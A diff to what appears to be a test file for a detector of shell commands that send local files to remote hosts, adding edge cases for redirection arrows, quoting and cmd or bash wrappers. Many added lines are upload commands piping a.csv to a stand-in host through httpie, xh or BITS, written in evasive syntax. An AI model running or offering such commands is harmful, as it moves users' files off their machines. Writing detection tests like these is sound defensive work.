@@ -242,6 +242,18 @@ def test_curl_to_this_pc_without_a_detour_is_still_left_alone():
     ("start http example.com < a.csv", "example.com"), ('cmd /c start "" http example.com < a.csv', "example.com"),
     ('cmd /c "type a.csv | start /b http example.com"', "example.com"),
     ("echo x | http :3000", ""),  # httpie's short form of this PC: an accepted cost (approval, condition 2)
+    # review 399, findings 2 and 3: an arrow stuck to a word, and a quoted or doubtful one that undoes no pipe
+    *((line, "example.com") for line in (
+        "xh example.com<a.csv", "http example.com<<<text", "xh example.com 0<a.csv", "xh<a.csv example.com", "xh< a.csv example.com",
+        "sudo<a.csv xh example.com", "exec<a.csv; xh example.com", "while read l; do xh example.com; done<a.csv",
+        "{ xh example.com; }<a.csv", "(xh example.com)<a.csv", "xh example.com</dev/null<a.csv", "http example.com '2'<a.csv",
+        "http example.com<a.csv>out.txt", "http GET https://example.com/u<a.csv", "xh -a< a.csv me example.com",
+        "cat a.csv | http -a '</dev/null' example.com", 'cat a.csv | http -a "</dev/null" example.com',
+        "cat a.csv | http -a \\</dev/null example.com", "cat a.csv | http example.com 2</dev/null",
+        "cat a.csv | while read l; do http -a '</dev/null' example.com; done", "cat a.csv | start http -a '</dev/null' example.com",
+        "bash -c \"http -a '</dev/null' example.com\" < a.csv", 'cmd /c "type a.csv | http -a ^</dev/null example.com"',
+        "cmd /c http example.com '<' a.csv", "cmd /c \"http example.com '<a.csv '\"",
+        "cmd /c \"http example.com </dev/null '<a.csv '\"", "http example.com \\<a.csv")),
     # brief 357: any BITS transfer but a download; the command socat runs
     *((f"Start-BitsTransfer -Source a.csv -Destination https://example.com/u {kind}", "example.com") for kind in (
         "-TransferType UploadReply", "-TransferType 1", "-TransferType:2", "-TransferType $t", "-TransferT UploadReply",
@@ -320,6 +332,9 @@ def test_other_programs_that_send_are_a_send(command, to):
     "http https://example.com < NUL", "http https://example.com <&-", "cat a | http https://example.com < /dev/null",
     "(cat a | sort); http https://example.com", "http https://example.com > out.json 2>&1", "http localhost:3000 < a.json",
     "cat a | xh http://127.0.0.1:3000/api", "while read h; do http https://example.com </dev/null; done < a",
+    # review 399: an arrow stuck to a word; text in quotes that only looks like one
+    "cat a | http https://example.com</dev/null", "xh localhost:3000<a.json", "http localhost:3000/api<a.json",
+    "http -a '<me>' https://example.com", "http https://example.com>out.json", 'cmd /c "http https://example.com <NUL"',
     "wget -e robots=off -r https://example.com", "wget -erobots=off https://example.com", "aria2c -oindex.iso https://x.example/f",
     "aria2c -x16 -s16 https://example.com/f.iso", "aria2c -Uinternet https://example.com/f.iso",
     "Start-BitsTransfer -Source https://example.com/f -Destination f",
